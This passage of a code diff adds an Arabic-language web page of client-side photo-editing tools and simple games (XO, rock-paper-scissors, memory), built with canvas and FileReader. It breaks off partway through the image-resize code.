@@ -1,0 +1,957 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>ألعابي - 15 لعبة صور + 5 ألعاب</title>
+<link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@400;700;900&display=swap" rel="stylesheet">
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Tajawal',sans-serif;background:linear-gradient(135deg,#0a0a1a,#1a1a3e,#0d0d2b);min-height:100vh;color:#fff;overflow-x:hidden}
+.header{text-align:center;padding:45px 20px 25px}
+.logo{font-size:3.8rem;font-weight:900;background:linear-gradient(45deg,#ff2d55,#ff9500,#ffcc00,#34c759,#00c7be,#5ac8fa,#007aff,#5856d6,#af52de,#ff2d55);background-size:200% auto;-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text;animation:rainbow 3s linear infinite}
+@keyframes rainbow{to{background-position:200% center}}
+.subtitle{color:rgba(255,255,255,0.55);font-size:1.15rem;margin-top:10px}
+.badge{display:inline-block;background:rgba(255,255,255,0.08);border:1px solid rgba(255,255,255,0.12);border-radius:20px;padding:6px 18px;font-size:0.85rem;margin-top:12px;color:rgba(255,255,255,0.6)}
+.container{max-width:1350px;margin:0 auto;padding:0 20px 30px}
+.games-grid{display:grid;grid-template-columns:repeat(4,1fr);gap:18px;margin-bottom:30px}
+@media(max-width:1100px){.games-grid{grid-template-columns:repeat(3,1fr)}}
+@media(max-width:800px){.games-grid{grid-template-columns:repeat(2,1fr)}}
+@media(max-width:500px){.games-grid{grid-template-columns:1fr}}
+.game-card{background:rgba(255,255,255,0.04);border:1px solid rgba(255,255,255,0.08);border-radius:18px;padding:24px 18px;text-align:center;transition:all 0.35s ease;cursor:pointer;position:relative;overflow:hidden;animation:cardIn 0.5s ease both}
+.game-card:hover{transform:translateY(-7px);border-color:var(--c);box-shadow:0 12px 30px rgba(0,0,0,0.4),0 0 20px var(--c2)}
+.game-card::before{content:'';position:absolute;top:0;left:0;width:100%;height:3px;background:linear-gradient(90deg,var(--c),var(--c2));opacity:0.7}
+.card-icon{font-size:2.6rem;margin-bottom:10px;display:block;transition:transform 0.3s}
+.game-card:hover .card-icon{transform:scale(1.15)}
+.card-title{font-size:1.05rem;font-weight:800;margin-bottom:8px}
+.card-desc{font-size:0.82rem;color:rgba(255,255,255,0.55);line-height:1.5;margin-bottom:14px;min-height:38px}
+.card-tag{display:inline-block;font-size:0.7rem;padding:3px 10px;border-radius:10px;margin-bottom:8px;font-weight:700}
+.tag-img{background:rgba(52,199,89,0.15);color:#34c759;border:1px solid rgba(52,199,89,0.3)}
+.tag-game{background:rgba(0,122,255,0.15);color:#5ac8fa;border:1px solid rgba(0,122,255,0.3)}
+.play-btn{background:linear-gradient(135deg,var(--c),var(--c2));color:#fff;border:none;padding:9px 26px;border-radius:30px;font-family:'Tajawal';font-size:0.9rem;font-weight:700;cursor:pointer;transition:all 0.25s;box-shadow:0 4px 12px rgba(0,0,0,0.25)}
+.play-btn:hover{transform:scale(1.06);box-shadow:0 6px 20px var(--c2)}
+@keyframes cardIn{from{opacity:0;transform:translateY(30px)}to{opacity:1;transform:translateY(0)}}
+.game-screen{display:none;position:fixed;top:0;left:0;width:100%;height:100%;background:#0a0a1a;z-index:9999;overflow-y:auto;padding:15px}
+.game-screen.active{display:block}
+.game-head{display:flex;justify-content:space-between;align-items:center;padding:12px 16px;background:rgba(255,255,255,0.04);border-radius:14px;margin-bottom:15px;border:1px solid rgba(255,255,255,0.06);position:sticky;top:0;z-index:10}
+.game-head h2{font-size:1.25rem}
+.back-btn{background:rgba(255,255,255,0.08);border:1px solid rgba(255,255,255,0.12);color:#fff;padding:7px 18px;border-radius:20px;cursor:pointer;font-family:'Tajawal';font-weight:700;font-size:0.9rem}
+.back-btn:hover{background:rgba(255,255,255,0.15)}
+.game-body{max-width:850px;margin:0 auto;padding-bottom:50px}
+.upload-zone{border:2px dashed rgba(255,255,255,0.15);border-radius:16px;padding:35px 20px;text-align:center;margin-bottom:18px;transition:all 0.3s;background:rgba(255,255,255,0.02);cursor:pointer}
+.upload-zone:hover{border-color:#5ac8fa;background:rgba(90,200,250,0.05)}
+.upload-zone input{display:none}
+.upload-btn{background:#007aff;color:#fff;border:none;padding:12px 35px;border-radius:25px;font-family:'Tajawal';font-size:1rem;font-weight:700;cursor:pointer;margin-top:10px}
+.upload-btn:hover{background:#0051d5}
+.preview-canvas{max-width:100%;border-radius:12px;display:block;margin:15px auto;background:#000;box-shadow:0 8px 25px rgba(0,0,0,0.4)}
+.controls{background:rgba(255,255,255,0.04);border-radius:14px;padding:18px;margin:15px 0;border:1px solid rgba(255,255,255,0.06)}
+.controls label{display:block;margin:10px 0 5px;font-size:0.9rem;color:rgba(255,255,255,0.7)}
+.controls input[type="range"]{width:100%;margin-bottom:8px;height:6px;-webkit-appearance:none;background:rgba(255,255,255,0.1);border-radius:3px;outline:none}
+.controls input[type="range"]::-webkit-slider-thumb{-webkit-appearance:none;width:18px;height:18px;background:#fff;border-radius:50%;cursor:pointer;box-shadow:0 2px 8px rgba(0,0,0,0.3)}
+.controls input[type="color"]{width:100%;height:42px;border:none;border-radius:10px;cursor:pointer;margin-bottom:10px}
+.controls input[type="text"],.controls input[type="number"]{width:100%;padding:10px;border-radius:10px;background:rgba(255,255,255,0.08);border:1px solid rgba(255,255,255,0.15);color:#fff;font-family:'Tajawal';font-size:1rem;text-align:center;margin-bottom:10px}
+.controls select{width:100%;padding:10px;border-radius:10px;background:rgba(255,255,255,0.08);border:1px solid rgba(255,255,255,0.15);color:#fff;font-family:'Tajawal';margin-bottom:10px}
+.btn-row{display:flex;gap:10px;flex-wrap:wrap;justify-content:center;margin-top:12px}
+.btn-primary{background:#34c759;color:#fff;border:none;padding:10px 28px;border-radius:25px;font-family:'Tajawal';font-weight:700;cursor:pointer;font-size:0.95rem;transition:transform 0.2s}
+.btn-secondary{background:rgba(255,255,255,0.08);color:#fff;border:1px solid rgba(255,255,255,0.15);padding:10px 28px;border-radius:25px;font-family:'Tajawal';font-weight:700;cursor:pointer;font-size:0.95rem;transition:transform 0.2s}
+.btn-danger{background:#ff2d55;color:#fff;border:none;padding:10px 28px;border-radius:25px;font-family:'Tajawal';font-weight:700;cursor:pointer;font-size:0.95rem;transition:transform 0.2s}
+.btn-primary:hover,.btn-secondary:hover,.btn-danger:hover{transform:scale(1.04)}
+.result-box{background:rgba(255,255,255,0.04);border-radius:16px;padding:25px;margin:15px 0;text-align:center;border:1px solid rgba(255,255,255,0.08)}
+.result-value{font-size:2.5rem;font-weight:900;color:#feca57;margin:10px 0}
+.game-board{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;max-width:300px;margin:20px auto}
+.tic-cell{background:rgba(255,255,255,0.06);border:1px solid rgba(255,255,255,0.1);border-radius:12px;height:90px;display:flex;align-items:center;justify-content:center;font-size:2.5rem;cursor:pointer;transition:all 0.2s;font-weight:900}
+.tic-cell:hover{background:rgba(255,255,255,0.1)}
+.tic-cell.x{color:#ff2d55}
+.tic-cell.o{color:#34c759}
+.rps-btn{font-size:3rem;background:rgba(255,255,255,0.06);border:2px solid rgba(255,255,255,0.1);border-radius:16px;padding:20px 30px;cursor:pointer;transition:all 0.2s;margin:5px}
+.rps-btn:hover{background:rgba(255,255,255,0.12);transform:scale(1.1);border-color:#ffcc00}
+.memory-grid{display:grid;grid-template-columns:repeat(4,1fr);gap:10px;max-width:400px;margin:20px auto}
+.mem-card{background:linear-gradient(135deg,#5856d6,#af52de);border-radius:12px;height:80px;display:flex;align-items:center;justify-content:center;font-size:1.5rem;font-weight:900;cursor:pointer;transition:all 0.3s;border:1px solid rgba(255,255,255,0.1)}
+.mem-card:hover{transform:scale(1.05)}
+.mem-card.flipped{background:rgba(255,255,255,0.08);font-size:1.2rem}
+.mem-card.matched{background:#34c759;opacity:0.6}
+.number-grid{display:grid;grid-template-columns:repeat(4,1fr);gap:8px;max-width:350px;margin:20px auto}
+.num-tile{background:rgba(255,255,255,0.06);border:1px solid rgba(255,255,255,0.1);border-radius:12px;height:70px;display:flex;align-items:center;justify-content:center;font-size:1.3rem;font-weight:800;cursor:pointer;transition:all 0.2s}
+.num-tile:hover{background:rgba(255,255,255,0.12)}
+.num-tile.empty{background:transparent;border-color:transparent;cursor:default}
+.sticker-canvas-container{position:relative;display:inline-block;margin:15px auto}
+.sticker-list{display:flex;gap:10px;flex-wrap:wrap;justify-content:center;margin:15px 0}
+.sticker-btn{font-size:2rem;background:rgba(255,255,255,0.08);border:1px solid rgba(255,255,255,0.12);border-radius:12px;padding:8px 14px;cursor:pointer;transition:all 0.2s}
+.sticker-btn:hover{background:rgba(255,255,255,0.15);transform:scale(1.1)}
+.pixel-canvas{image-rendering:pixelated}
+.footer{text-align:center;padding:25px;color:rgba(255,255,255,0.3);font-size:0.85rem;border-top:1px solid rgba(255,255,255,0.05);margin-top:20px}
+::-webkit-scrollbar{width:8px}
+::-webkit-scrollbar-track{background:#0a0a1a}
+::-webkit-scrollbar-thumb{background:#5856d6;border-radius:4px}
+</style>
+<script src="script.js"></script>
+</head>
+<body>
+
+<div id="mainPage">
+<header class="header">
+<h1 class="logo">ألعابي</h1>
+<p class="subtitle">15 لعبة على صورك + 5 ألعاب تفاعلية - كلها حقيقية 100%</p>
+<div class="badge">🖼️ 15 لعبة صور &nbsp;|&nbsp; 🎮 5 ألعاب بدون صور</div>
+</header>
+<main class="container">
+<div class="games-grid" id="gamesGrid"></div>
+</main>
+<footer class="footer">ألعابي 2026 - جميع الألعاب تعمل بشكل حقيقي</footer>
+</div>
+
+<div id="gameScreens"></div>
+
+<script>
+// ==================== GAMES DATA ====================
+const games=[
+{id:1,title:"تلوين الصور",desc:"غيّر ألوان صورتك بالكامل بألوان زاهية",icon:"🎨",btn:"افتح",c:"#ff9500",c2:"rgba(255,149,0,0.3)",tag:"صور",tagClass:"tag-img"},
+{id:2,title:"قص الصور",desc:"اقتص الجزء الذي تريده من صورتك بدقة",icon:"✂️",btn:"افتح",c:"#ff2d55",c2:"rgba(255,45,85,0.3)",tag:"صور",tagClass:"tag-img"},
+{id:3,title:"إطار أنيق",desc:"زيّن صورتك بإطارات ملونة جميلة",icon:"🖼️",btn:"افتح",c:"#00c7be",c2:"rgba(0,199,190,0.3)",tag:"صور",tagClass:"tag-img"},
+{id:4,title:"تدوير الصور",desc:"أدر صورتك بأي زاوية تريدها",icon:"🔄",btn:"افتح",c:"#007aff",c2:"rgba(0,122,255,0.3)",tag:"صور",tagClass:"tag-img"},
+{id:5,title:"تقليب الصور",desc:"اعكس صورتك أفقياً أو رأسياً",icon:"🔃",btn:"افتح",c:"#ffcc00",c2:"rgba(255,204,0,0.3)",tag:"صور",tagClass:"tag-img"},
+{id:6,title:"فلاتر الصور",desc:"طبق فلاتر رهيبة: أبيض وأسود، سيبيا، وغيرها",icon:"✨",btn:"افتح",c:"#af52de",c2:"rgba(175,82,222,0.3)",tag:"صور",tagClass:"tag-img"},
+{id:7,title:"نص على الصور",desc:"اكتب ما تريد على صورتك بخطوط وألوان مختلفة",icon:"📝",btn:"افتح",c:"#5ac8fa",c2:"rgba(90,200,250,0.3)",tag:"صور",tagClass:"tag-img"},
+{id:8,title:"دمج صورتين",desc:"اخلط صورتين معاً بتأثيرات شفافية رائعة",icon:"🔀",btn:"افتح",c:"#34c759",c2:"rgba(52,199,89,0.3)",tag:"صور",tagClass:"tag-img"},
+{id:9,title:"تغيير الحجم",desc:"كبّر أو صغّر صورتك لأي أبعاد تحتاجها",icon:"📐",btn:"افتح",c:"#5856d6",c2:"rgba(88,86,214,0.3)",tag:"صور",tagClass:"tag-img"},
+{id:10,title:"تحويل لرسم",desc:"حوّل صورتك إلى رسم بالألوان أو بالخطوط",icon:"🖌️",btn:"افتح",c:"#ff6b35",c2:"rgba(255,107,53,0.3)",tag:"صور",tagClass:"tag-img"},
+{id:11,title:"صورة داخل صورة",desc:"ضع صورة داخل صورة أخرى بتأثيرات احترافية",icon:"🪞",btn:"افتح",c:"#e85d75",c2:"rgba(232,93,117,0.3)",tag:"صور",tagClass:"tag-img"},
+{id:12,title:"تأثير البكسل",desc:"حوّل صورتك إلى فن بكسلي كلاسيكي",icon:"👾",btn:"افتح",c:"#e74c3c",c2:"rgba(231,76,60,0.3)",tag:"صور",tagClass:"tag-img"},
+{id:13,title:"صانع الملصقات",desc:"اقتص جزءاً من صورتك واصنع منه ملصقاً",icon:"🏷️",btn:"افتح",c:"#3498db",c2:"rgba(52,152,219,0.3)",tag:"صور",tagClass:"tag-img"},
+{id:14,title:"تأثير النيون",desc:"أضف توهجاً نيونياً ساحراً على حواف صورتك",icon:"💡",btn:"افتح",c:"#2ecc71",c2:"rgba(46,204,113,0.3)",tag:"صور",tagClass:"tag-img"},
+{id:15,title:"مجمّع الصور",desc:"اجمع عدة صور في صورة واحدة جميلة",icon:"🧩",btn:"افتح",c:"#9b59b6",c2:"rgba(155,89,182,0.3)",tag:"صور",tagClass:"tag-img"},
+{id:16,title:"لعبة XO",desc:"الكلاسيكية! اهزم الكمبيوتر في XO",icon:"⭕",btn:"افتح",c:"#ff2d55",c2:"rgba(255,45,85,0.3)",tag:"لعبة",tagClass:"tag-game"},
+{id:17,title:"حجر ورقة مقص",desc:"العب ضد الكمبيوتر واربح!",icon:"✊",btn:"افتح",c:"#ffcc00",c2:"rgba(255,204,0,0.3)",tag:"لعبة",tagClass:"tag-game"},
+{id:18,title:"خمن الرقم",desc:"خمن الرقم السري بين 1 و 100",icon:"🎯",btn:"افتح",c:"#e67e22",c2:"rgba(230,126,34,0.3)",tag:"لعبة",tagClass:"tag-game"},
+{id:19,title:"ترتيب الأرقام",desc:"رتب الأرقام من 1 إلى 15 بأسرع وقت",icon:"🔢",btn:"افتح",c:"#f39c12",c2:"rgba(243,156,18,0.3)",tag:"لعبة",tagClass:"tag-game"},
+{id:20,title:"لعبة الذاكرة",desc:"ابحث عن الأزواج المتطابقة في أقل محاولات",icon:"🧠",btn:"افتح",c:"#e85d75",c2:"rgba(232,93,117,0.3)",tag:"لعبة",tagClass:"tag-game"}
+];
+
+let currentImg=null,currentFile=null,img2b=null;
+let collageImages=[],stickerList=[],currentSticker='😀';
+
+function renderMain(){
+const g=document.getElementById('gamesGrid');
+games.forEach((gm,i)=>{
+const d=document.createElement('div');
+d.className='game-card';
+d.style.setProperty('--c',gm.c);d.style.setProperty('--c2',gm.c2);
+d.style.animationDelay=`${i*0.04}s`;
+d.innerHTML=`<span class="card-tag ${gm.tagClass}">${gm.tag}</span><span class="card-icon">${gm.icon}</span><h3 class="card-title">${gm.title}</h3><p class="card-desc">${gm.desc}</p><button class="play-btn" onclick="openGame(${gm.id})">${gm.btn}</button>`;
+g.appendChild(d);
+});
+}
+
+function openGame(id){
+document.getElementById('mainPage').style.display='none';
+let s=document.getElementById('game-'+id);
+if(!s){
+s=document.createElement('div');
+s.id='game-'+id;s.className='game-screen';
+const gm=games.find(x=>x.id===id);
+s.innerHTML=`<div class="game-head"><h2>${gm.icon} ${gm.title}</h2><button class="back-btn" onclick="backMain()">← رجوع</button></div><div class="game-body" id="body-${id}"></div>`;
+document.getElementById('gameScreens').appendChild(s);
+initGame(id);
+}
+s.classList.add('active');
+window.scrollTo(0,0);
+}
+function backMain(){
+document.querySelectorAll('.game-screen').forEach(s=>s.classList.remove('active'));
+document.getElementById('mainPage').style.display='block';
+}
+
+function uploadBox(id,accept,multiple=false){
+return `<div class="upload-zone" onclick="document.getElementById('f-${id}').click()">
+<p style="font-size:1.1rem;margin-bottom:8px">📁 اضغط لاختيار صورة من هاتفك</p>
+<p style="font-size:0.85rem;color:rgba(255,255,255,0.4)">JPEG, PNG, WEBP</p>
+<input type="file" id="f-${id}" accept="${accept}" ${multiple?'multiple':''} onchange="handle${id}(this)">
+<br><button class="upload-btn" type="button">اختيار صورة</button>
+</div>`;
+}
+function readFile(input,callback){
+if(!input.files||!input.files[0])return;
+const f=input.files[0];
+const r=new FileReader();
+r.onload=e=>{const img=new Image();img.onload=()=>{currentImg=img;currentFile=f;callback(img,f);};img.src=e.target.result;};
+r.readAsDataURL(f);
+}
+function readMulti(input,callback){
+const files=Array.from(input.files||[]);
+const imgs=[];
+let done=0;
+files.forEach(file=>{
+const r=new FileReader();
+r.onload=e=>{const img=new Image();img.onload=()=>{imgs.push(img);done++;if(done===files.length)callback(imgs,files);};img.src=e.target.result;};
+r.readAsDataURL(file);
+});
+}
+function makeCanvas(w,h){const c=document.createElement('canvas');c.width=w;c.height=h;return c;}
+function downloadCanvas(canvas,name){
+const a=document.createElement('a');a.download=name;a.href=canvas.toDataURL('image/png');a.click();
+}
+
+// ==================== GAME 1: COLOR TINT ====================
+function initGame(id){
+const el=document.getElementById('body-'+id);
+
+if(id===1){
+el.innerHTML=uploadBox(1,'image/*')+'<div id="r1"></div>';
+window.handle1=function(input){
+readFile(input,(img)=>{
+document.getElementById('r1').innerHTML=`<canvas id="c1" class="preview-canvas" width="${img.width}" height="${img.height}"></canvas>
+<div class="controls"><label>اختر اللون</label><input type="color" id="cl1" value="#ff0000" oninput="doColor1()">
+<label>الشدة: <span id="op1-v">50</span>%</label><input type="range" id="op1" min="0" max="100" value="50" oninput="doColor1()">
+<div class="btn-row"><button class="btn-primary" onclick="dl1()">💾 حفظ</button></div></div>`;
+document.getElementById('c1').getContext('2d').drawImage(img,0,0);
+});
+};
+window.doColor1=function(){
+if(!currentImg)return;
+const c=document.getElementById('c1');const ctx=c.getContext('2d');
+ctx.drawImage(currentImg,0,0);
+const op=parseInt(document.getElementById('op1').value)/100;
+document.getElementById('op1-v').textContent=parseInt(op*100);
+ctx.globalCompositeOperation='source-atop';
+ctx.fillStyle=document.getElementById('cl1').value;
+ctx.globalAlpha=op;
+ctx.fillRect(0,0,c.width,c.height);
+ctx.globalAlpha=1;ctx.globalCompositeOperation='source-over';
+};
+window.dl1=function(){downloadCanvas(document.getElementById('c1'),'colored.png');};
+}
+
+// ==================== GAME 2: CROP ====================
+if(id===2){
+el.innerHTML=uploadBox(2,'image/*')+'<div id="r2"></div>';
+window.handle2=function(input){
+readFile(input,(img)=>{
+document.getElementById('r2').innerHTML=`<canvas id="c2" class="preview-canvas" width="${img.width}" height="${img.height}"></canvas>
+<div class="controls">
+<label>من اليسار: <span id="l2-v">0</span>%</label><input type="range" id="l2" min="0" max="50" value="0" oninput="doCrop2()">
+<label>من اليمين: <span id="r2-v">0</span>%</label><input type="range" id="r2" min="0" max="50" value="0" oninput="doCrop2()">
+<label>من الأعلى: <span id="t2-v">0</span>%</label><input type="range" id="t2" min="0" max="50" value="0" oninput="doCrop2()">
+<label>من الأسفل: <span id="b2-v">0</span>%</label><input type="range" id="b2" min="0" max="50" value="0" oninput="doCrop2()">
+<div class="btn-row"><button class="btn-primary" onclick="dlCrop2()">💾 حفظ المقتطع</button></div>
+</div>`;
+doCrop2();
+});
+};
+window.doCrop2=function(){
+if(!currentImg)return;
+const c=document.getElementById('c2');const ctx=c.getContext('2d');
+ctx.clearRect(0,0,c.width,c.height);ctx.drawImage(currentImg,0,0);
+const l=parseInt(document.getElementById('l2').value)/100;
+const r=parseInt(document.getElementById('r2').value)/100;
+const t=parseInt(document.getElementById('t2').value)/100;
+const b=parseInt(document.getElementById('b2').value)/100;
+document.getElementById('l2-v').textContent=parseInt(l*100);
+document.getElementById('r2-v').textContent=parseInt(r*100);
+document.getElementById('t2-v').textContent=parseInt(t*100);
+document.getElementById('b2-v').textContent=parseInt(b*100);
+ctx.strokeStyle='#ff2d55';ctx.lineWidth=4;
+ctx.strokeRect(c.width*l,c.height*t,c.width*(1-l-r),c.height*(1-t-b));
+};
+window.dlCrop2=function(){
+if(!currentImg)return;
+const l=parseInt(document.getElementById('l2').value)/100;
+const r=parseInt(document.getElementById('r2').value)/100;
+const t=parseInt(document.getElementById('t2').value)/100;
+const b=parseInt(document.getElementById('b2').value)/100;
+const w=currentImg.width*(1-l-r);const h=currentImg.height*(1-t-b);
+const c=makeCanvas(w,h);
+c.getContext('2d').drawImage(currentImg,currentImg.width*l,currentImg.height*t,w,h,0,0,w,h);
+downloadCanvas(c,'cropped.png');
+};
+}
+
+// ==================== GAME 3: FRAME ====================
+if(id===3){
+el.innerHTML=uploadBox(3,'image/*')+'<div id="r3"></div>';
+window.handle3=function(input){
+readFile(input,(img)=>{
+document.getElementById('r3').innerHTML=`<canvas id="c3" class="preview-canvas" width="${img.width+80}" height="${img.height+80}"></canvas>
+<div class="controls"><div class="btn-row">
+<button class="btn-secondary" onclick="doFrame3('#fff')">⚪ أبيض</button>
+<button class="btn-secondary" onclick="doFrame3('#000')">⚫ أسود</button>
+<button class="btn-secondary" onclick="doFrame3('#ff9500')">🟠 برتقالي</button>
+<button class="btn-secondary" onclick="doFrame3('#ff2d55')">🔴 وردي</button>
+<button class="btn-secondary" onclick="doFrame3('#34c759')">🟢 أخضر</button>
+<button class="btn-secondary" onclick="doFrame3('#007aff')">🔵 أزرق</button>
+<button class="btn-secondary" onclick="doFrame3('#ffd700')">🟡 ذهبي</button>
+<button class="btn-primary" onclick="dl3()">💾 حفظ</button>
+</div></div>`;
+doFrame3('#fff');
+});
+};
+window.doFrame3=function(color){
+if(!currentImg)return;
+const c=document.getElementById('c3');const ctx=c.getContext('2d');
+ctx.fillStyle=color;ctx.fillRect(0,0,c.width,c.height);
+ctx.drawImage(currentImg,40,40);
+};
+window.dl3=function(){downloadCanvas(document.getElementById('c3'),'framed.png');};
+}
+
+// ==================== GAME 4: ROTATE ====================
+if(id===4){
+el.innerHTML=uploadBox(4,'image/*')+'<div id="r4"></div>';
+window.handle4=function(input){
+readFile(input,(img)=>{
+document.getElementById('r4').innerHTML=`<canvas id="c4" class="preview-canvas" width="${img.width}" height="${img.height}"></canvas>
+<div class="controls">
+<label>الزاوية: <span id="a4-v">0</span>°</label><input type="range" id="a4" min="0" max="360" value="0" oninput="doRotate4()">
+<div class="btn-row"><button class="btn-primary" onclick="dlRotate4()">💾 حفظ</button></div>
+</div>`;
+doRotate4();
+});
+};
+window.doRotate4=function(){
+if(!currentImg)return;
+const ang=parseInt(document.getElementById('a4').value)*Math.PI/180;
+document.getElementById('a4-v').textContent=parseInt(ang*180/Math.PI);
+const c=document.getElementById('c4');const ctx=c.getContext('2d');
+ctx.clearRect(0,0,c.width,c.height);
+ctx.save();ctx.translate(c.width/2,c.height/2);ctx.rotate(ang);
+ctx.drawImage(currentImg,-currentImg.width/2,-currentImg.height/2);
+ctx.restore();
+};
+window.dlRotate4=function(){
+const ang=parseInt(document.getElementById('a4').value)*Math.PI/180;
+const s=Math.abs(Math.sin(ang)),co=Math.abs(Math.cos(ang));
+const w=currentImg.width*co+currentImg.height*s;
+const h=currentImg.width*s+currentImg.height*co;
+const canvas=makeCanvas(w,h);
+const ctx=canvas.getContext('2d');
+ctx.translate(w/2,h/2);ctx.rotate(ang);
+ctx.drawImage(currentImg,-currentImg.width/2,-currentImg.height/2);
+downloadCanvas(canvas,'rotated.png');
+};
+}
+
+// ==================== GAME 5: FLIP ====================
+if(id===5){
+el.innerHTML=uploadBox(5,'image/*')+'<div id="r5"></div>';
+window.handle5=function(input){
+readFile(input,(img)=>{
+document.getElementById('r5').innerHTML=`<canvas id="c5" class="preview-canvas" width="${img.width}" height="${img.height}"></canvas>
+<div class="controls"><div class="btn-row">
+<button class="btn-secondary" onclick="doFlip5('h')">↔️ أفقي</button>
+<button class="btn-secondary" onclick="doFlip5('v')">↕️ رأسي</button>
+<button class="btn-secondary" onclick="doFlip5('b')">🔃 الاثنين</button>
+<button class="btn-primary" onclick="dl5()">💾 حفظ</button>
+</div></div>`;
+document.getElementById('c5').getContext('2d').drawImage(img,0,0);
+});
+};
+window.doFlip5=function(type){
+if(!currentImg)return;
+const c=document.getElementById('c5');const ctx=c.getContext('2d');
+ctx.clearRect(0,0,c.width,c.height);ctx.save();
+if(type==='h'){ctx.translate(c.width,0);ctx.scale(-1,1);}
+else if(type==='v'){ctx.translate(0,c.height);ctx.scale(1,-1);}
+else if(type==='b'){ctx.translate(c.width,c.height);ctx.scale(-1,-1);}
+ctx.drawImage(currentImg,0,0);ctx.restore();
+};
+window.dl5=function(){downloadCanvas(document.getElementById('c5'),'flipped.png');};
+}
+
+// ==================== GAME 6: FILTERS ====================
+if(id===6){
+el.innerHTML=uploadBox(6,'image/*')+'<div id="r6"></div>';
+window.handle6=function(input){
+readFile(input,(img)=>{
+document.getElementById('r6').innerHTML=`<canvas id="c6" class="preview-canvas" width="${img.width}" height="${img.height}"></canvas>
+<div class="controls"><div class="btn-row">
+<button class="btn-secondary" onclick="applyFilter6('none')">🔄 الأصلي</button>
+<button class="btn-secondary" onclick="applyFilter6('grayscale(100%)')">⬛ أبيض وأسود</button>
+<button class="btn-secondary" onclick="applyFilter6('sepia(100%)')">🟤 سيبيا</button>
+<button class="btn-secondary" onclick="applyFilter6('invert(100%)')">🔄 معكوس</button>
+<button class="btn-secondary" onclick="applyFilter6('hue-rotate(90deg)')">🌈 ألوان</button>
+<button class="btn-secondary" onclick="applyFilter6('blur(5px)')">💨 ضبابي</button>
+<button class="btn-secondary" onclick="applyFilter6('contrast(150%) saturate(150%)')">⚡ حيوي</button>
+<button class="btn-secondary" onclick="applyFilter6('brightness(120%) sepia(30%)')">☀️ دافئ</button>
+</div><div class="btn-row"><button class="btn-primary" onclick="dl6()">💾 حفظ</button></div></div>`;
+document.getElementById('c6').getContext('2d').drawImage(img,0,0);
+});
+};
+window.applyFilter6=function(flt){
+if(!currentImg)return;
+const c=document.getElementById('c6');const ctx=c.getContext('2d');
+ctx.filter=flt;
+ctx.clearRect(0,0,c.width,c.height);
+ctx.drawImage(currentImg,0,0);
+ctx.filter='none';
+};
+window.dl6=function(){downloadCanvas(document.getElementById('c6'),'filtered.png');};
+}
+
+// ==================== GAME 7: TEXT ON IMAGE ====================
+if(id===7){
+el.innerHTML=uploadBox(7,'image/*')+'<div id="r7"></div>';
+window.handle7=function(input){
+readFile(input,(img)=>{
+document.getElementById('r7').innerHTML=`<canvas id="c7" class="preview-canvas" width="${img.width}" height="${img.height}"></canvas>
+<div class="controls">
+<input type="text" id="txt7" placeholder="اكتب النص هنا..." value="ألعابي" style="width:100%;padding:12px;border-radius:10px;background:rgba(255,255,255,0.08);border:1px solid rgba(255,255,255,0.15);color:#fff;font-family:'Tajawal';font-size:1rem;text-align:center;margin-bottom:10px">
+<label>الحجم</label><input type="range" id="ts7" min="20" max="200" value="60" oninput="drawText7()">
+<label>الموقع X</label><input type="range" id="tx7" min="0" max="100" value="50" oninput="drawText7()">
+<label>الموقع Y</label><input type="range" id="ty7" min="0" max="100" value="50" oninput="drawText7()">
+<label>اللون</label><input type="color" id="tc7" value="#ffffff" oninput="drawText7()" style="width:100%;height:40px;border:none;border-radius:10px">
+<div class="btn-row"><button class="btn-primary" onclick="dl7()">💾 حفظ</button></div>
+</div>`;
+drawText7();
+});
+};
+window.drawText7=function(){
+if(!currentImg)return;
+const c=document.getElementById('c7');const ctx=c.getContext('2d');
+ctx.drawImage(currentImg,0,0);
+const txt=document.getElementById('txt7').value;
+if(txt){
+const sz=parseInt(document.getElementById('ts7').value);
+const x=parseInt(document.getElementById('tx7').value)/100*c.width;
+const y=parseInt(document.getElementById('ty7').value)/100*c.height;
+const cl=document.getElementById('tc7').value;
+ctx.font=`bold ${sz}px Tajawal`;
+ctx.fillStyle=cl;
+ctx.textAlign='center';
+ctx.textBaseline='middle';
+ctx.shadowColor='rgba(0,0,0,0.5)';
+ctx.shadowBlur=10;
+ctx.fillText(txt,x,y);
+ctx.shadowBlur=0;
+}
+};
+window.dl7=function(){downloadCanvas(document.getElementById('c7'),'text-photo.png');};
+}
+
+// ==================== GAME 8: MERGE IMAGES ====================
+if(id===8){
+el.innerHTML=uploadBox(8,'image/*',false,"📁 الصورة الأولى")+'<div id="r8-2"></div><div id="r8"></div>';
+window.handle8=function(input){
+readFile(input,(img)=>{
+currentImg=img;
+document.getElementById('r8-2').innerHTML=uploadBox('8b','image/*',false,"📁 الصورة الثانية")+'<div id="r8-controls"></div>';
+window.handle8b=function(input2){
+readFile(input2,(img2)=>{
+document.getElementById('r8-controls').innerHTML=`<canvas id="c8" class="preview-canvas" width="${Math.max(currentImg.width,img2.width)}" height="${Math.max(currentImg.height,img2.height)}"></canvas>
+<div class="controls">
+<label>شفافية الصورة الثانية: <span id="op8-v">50</span>%</label><input type="range" id="op8" min="0" max="100" value="50" oninput="doMerge8()">
+<label>الموقع X</label><input type="range" id="mx8" min="0" max="100" value="50" oninput="doMerge8()">
+<label>الموقع Y</label><input type="range" id="my8" min="0" max="100" value="50" oninput="doMerge8()">
+<div class="btn-row"><button class="btn-primary" onclick="dl8()">💾 حفظ</button></div>
+</div>`;
+window.img2b=img2;
+doMerge8();
+});
+};
+});
+};
+window.doMerge8=function(){
+if(!currentImg||!window.img2b)return;
+const c=document.getElementById('c8');const ctx=c.getContext('2d');
+ctx.clearRect(0,0,c.width,c.height);
+ctx.drawImage(currentImg,0,0,c.width,c.height);
+const op=parseInt(document.getElementById('op8').value)/100;
+const x=parseInt(document.getElementById('mx8').value)/100*c.width-window.img2b.width/2;
+const y=parseInt(document.getElementById('my8').value)/100*c.height-window.img2b.height/2;
+ctx.globalAlpha=op;
+ctx.drawImage(window.img2b,x,y);
+ctx.globalAlpha=1;
+document.getElementById('op8-v').textContent=parseInt(op*100);
+};
+window.dl8=function(){downloadCanvas(document.getElementById('c8'),'merged.png');};
+}
+
+// ==================== GAME 9: RESIZE ====================
+if(id===9){
+el.innerHTML=uploadBox(9,'image/*')+'<div id="r9"></div>';
+window.handle9=function(input){
